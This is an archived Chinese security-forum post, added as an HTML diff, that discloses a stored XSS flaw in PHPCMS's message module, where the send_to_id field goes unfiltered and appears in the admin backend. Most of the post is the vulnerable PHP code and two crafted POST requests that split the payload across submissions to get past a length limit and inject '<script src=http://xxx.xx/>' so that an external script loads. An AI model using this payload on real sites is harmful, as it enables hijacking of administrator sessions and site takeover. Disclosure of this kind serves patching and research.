@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【鸡肋2】Phpcms xss</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【鸡肋2】Phpcms xss</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2013-07-13 01:16:09
+
+<br>
+
+浏览：5255
+
+&nbsp;&nbsp;
+
+评论：32
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【鸡肋2】Phpcms xss</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-13 01:16:09</span>
+<span class="meta_comments"><a href="articles-23498.html#comments">32</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">5255</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近戒烟，总是戒不掉，坚持了一个月 后来还是忍不住抽了几口<br>
+结果停不住了，最多的时候有大概2个月 一天3包的样子<br>
+抽到最后抽什么烟感觉都没味道了，顺便求个戒烟的法子。<br>
+<br>
+也是以前的存货了，不知道有木有修复<br>
+message/index.php<div id="code0"><pre><code class="php">public function reply() {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(isset($_POST['dosubmit'])) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$messageid = intval($_POST['info']['replyid']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//判断当前会员，是否可发，短消息．<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;message_db-&gt;messagecheck($this-&gt;_userid);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//检查此消息是否有权限回复<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;check_user($messageid,'to');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info = array();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['send_from_id'] = $this-&gt;_username;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['message_time'] = SYS_TIME;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['status'] = '1';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['folder'] = 'inbox';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['content'] = safe_replace($_POST['info']['content']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['subject'] = safe_replace($_POST['info']['subject']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$info['replyid'] = intval($_POST['info']['replyid']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(empty($_POST['info']['send_to_id'])) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; showmessage(L('user_noempty'),HTTP_REFERER);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $info['send_to_id'] = $_POST['info']['send_to_id'];//send to id没过滤<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$messageid = $this-&gt;message_db-&gt;insert($info,true);//插入了 后台可以查看<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(!$messageid) return FALSE;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;showmessage(L('operation_success'),HTTP_REFERER);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$show_validator = $show_scroll = $show_header = true;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;include template('message', 'send');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp; <br>
+}</code></pre></div>因为有长度限制 但是我们可以提交俩次 然后闭合 就可以插入我们的代码了。也是比较鸡肋<div id="code1"><pre><code class="php">POST<br>
+[url]http://127.0.0.1/phpcms/index.php?m=message&amp;c=index&amp;a=send[/url]<br>
+info%5Bsend_to_id%5D=*/&lt;/script&gt;&amp;info%5Bsubject%5D=12'"&lt;SSSS&gt;&lt;&gt;21312&amp;info%5Bcontent%5D=3123123&amp;code=VWKM&amp;dosubmit=%C8%B7+%B6%A8<br>
+第二次POS，下面的长度已经是极限了所以需要很短的URL..<br>
+info%5Bsend_to_id%5D=&lt;script src=http://xxx.xx/&gt;/*&amp;info%5Bsubject%5D=12'"&lt;SSSS&gt;&lt;&gt;21312&amp;info%5Bcontent%5D=3123123&amp;code=VWKM&amp;dosubmit=%C8%B7+%B6%A8<br>
+然后这样就能突破长度限制</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
